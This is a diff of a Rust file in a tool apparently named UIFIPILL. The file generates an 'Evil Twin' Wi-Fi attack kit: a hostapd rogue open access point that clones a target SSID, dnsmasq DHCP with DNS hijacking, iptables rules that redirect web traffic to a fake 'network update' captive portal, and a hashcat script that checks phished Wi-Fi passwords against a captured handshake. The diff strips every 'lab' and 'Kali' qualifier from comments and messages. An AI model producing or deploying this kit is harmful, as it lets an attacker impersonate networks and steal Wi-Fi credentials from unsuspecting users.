@@ -1,4 +1,4 @@
-// Evil Twin — generador de kit de lab + verificación de candidatos (lab).
+// Evil Twin — generador de kit + verificación de candidatos.
 //
 // Arquitectura (patrón fluxion/airgeddon, adaptado):
 //   rogue AP abierto (mismo SSID) + DHCP + DNS hijack → portal cautivo →
@@ -6,7 +6,7 @@
 //   capturado antes (sin falsos positivos).
 //
 // Honestidad de diseño:
-// - El kit (hostapd+dnsmasq+portal) se GENERA aquí pero se EJECUTA en Kali
+// - El kit (hostapd+dnsmasq+portal) se GENERA aquí pero se EJECUTA en Linux
 //   con 2 adaptadores. Ningún RF se finge en Windows.
 // - verify_candidate SÍ corre aquí: usa el hashcat.exe nativo con una
 //   wordlist temporal de 1 candidato y comprueba con --show. Sirve para
@@ -33,7 +33,7 @@ fn safe_name(ssid: &str) -> String {
 
 fn hostapd_conf(ssid: &str, channel: u8, iface: &str) -> String {
     format!(
-        "# UIFIPILL Evil Twin — rogue AP ABIERTO con el mismo SSID (lab Kali)\n\
+        "# UIFIPILL Evil Twin — rogue AP ABIERTO con el mismo SSID (Linux)\n\
          # Uso: sudo hostapd hostapd.conf\n\
          interface={iface}\n\
          driver=nl80211\n\
@@ -54,7 +54,7 @@ fn dnsmasq_conf(gateway: &str) -> String {
         .map(|(b, _)| b.to_string())
         .unwrap_or_else(|| "192.168.254".into());
     format!(
-        "# UIFIPILL Evil Twin — DHCP + hijack DNS al portal (lab Kali)\n\
+        "# UIFIPILL Evil Twin — DHCP + hijack DNS al portal (Linux)\n\
          # Uso: sudo dnsmasq -C dnsmasq.conf\n\
          interface={{IFACE_AP}}\n\
          dhcp-range={base}.100,{base}.200,12h\n\
@@ -69,7 +69,7 @@ fn dnsmasq_conf(gateway: &str) -> String {
 
 fn portal_html(ssid: &str) -> String {
     format!(
-        r#"<!-- UIFIPILL Evil Twin — portal de lab. SOLO redes propias. -->
+        r#"<!-- UIFIPILL Evil Twin — portal. SOLO redes propias. -->
 <!DOCTYPE html><html lang="es"><head><meta charset="UTF-8">
 <meta name="viewport" content="width=device-width,initial-scale=1">
 <title>Actualización de red</title>
@@ -145,7 +145,7 @@ fn portal_py(hash_name: &str) -> String {
 
 fn verify_sh() -> &'static str {
     "#!/bin/bash\n\
-     # UIFIPILL — verifica 1 candidato contra el .22000 (lab Kali)\n\
+     # UIFIPILL — verifica 1 candidato contra el .22000 (Linux)\n\
      # Uso: ./verify.sh <hash.22000> <candidato>\n\
      echo \"$2\" > /tmp/cand.txt\n\
      hashcat -m 22000 -a 0 \"$1\" /tmp/cand.txt --potfile-path /tmp/evilpot --quiet --force\n\
@@ -155,7 +155,7 @@ fn verify_sh() -> &'static str {
 fn run_sh(gateway: &str) -> String {
     format!(
         "#!/bin/bash\n\
-         # UIFIPILL Evil Twin — orquestador (lab Kali, 2 adaptadores)\n\
+         # UIFIPILL Evil Twin — orquestador (Linux, 2 adaptadores)\n\
          # 1) AP rogue en iface AP:  sudo hostapd hostapd.conf\n\
          # 2) DHCP+DNS:              sudo dnsmasq -C dnsmasq.conf   (edita {{IFACE_AP}})\n\
          # 3) IP del portal:         sudo ip addr add {gw}/24 dev <IFACE_AP>\n\
@@ -164,17 +164,17 @@ fn run_sh(gateway: &str) -> String {
          # 6) iptables: redirige 80/443 al portal:\n\
          #    sudo iptables -t nat -A PREROUTING -i <IFACE_AP> -p tcp --dport 80 -j DNAT --to {gw}:80\n\
          #    sudo iptables -t nat -A PREROUTING -i <IFACE_AP> -p tcp --dport 443 -j DNAT --to {gw}:80\n\
-         echo \"Kit Evil Twin listo. Sigue los pasos de README.txt (solo tu lab).\"\n",
+         echo \"Kit Evil Twin listo. Sigue los pasos de README.txt (solo tu red).\"\n",
         gw = gateway,
     )
 }
 
 fn readme_txt(ssid: &str) -> String {
     format!(
-        "UIFIPILL Evil Twin — SOLO tu laboratorio.\n\
+        "UIFIPILL Evil Twin — SOLO tu red.\n\
          \n\
          Flujo (patrón fluxion): captura el handshake/PMKID del SSID \"{ssid}\"\n\
-         (sección PMKID), genera este kit, levanta el rogue en Kali y el portal\n\
+         (sección PMKID), genera este kit, levanta el rogue en Linux y el portal\n\
          verifica cada clave contra ese hash. Sin handshake previo NO hay\n\
          verificación posible: captúralo primero.\n\
          \n\
@@ -183,7 +183,7 @@ fn readme_txt(ssid: &str) -> String {
     )
 }
 
-/// Comando: genera el kit Evil Twin de lab en disco.
+/// Comando: genera el kit Evil Twin en disco.
 #[command]
 pub async fn gen_eviltwin_kit(
     _app: AppHandle,
@@ -226,7 +226,7 @@ pub async fn gen_eviltwin_kit(
     Ok(CmdResponse {
         success: true,
         output: format!(
-            "Kit Evil Twin → {}/\n{}\nColoca tu {}.22000 como {}/{} y sigue README.txt (Kali, 2 adaptadores).",
+            "Kit Evil Twin → {}/\n{}\nColoca tu {}.22000 como {}/{} y sigue README.txt (Linux, 2 adaptadores).",
             dir,
             written.join("\n"),
             safe_name(ssid.trim()),
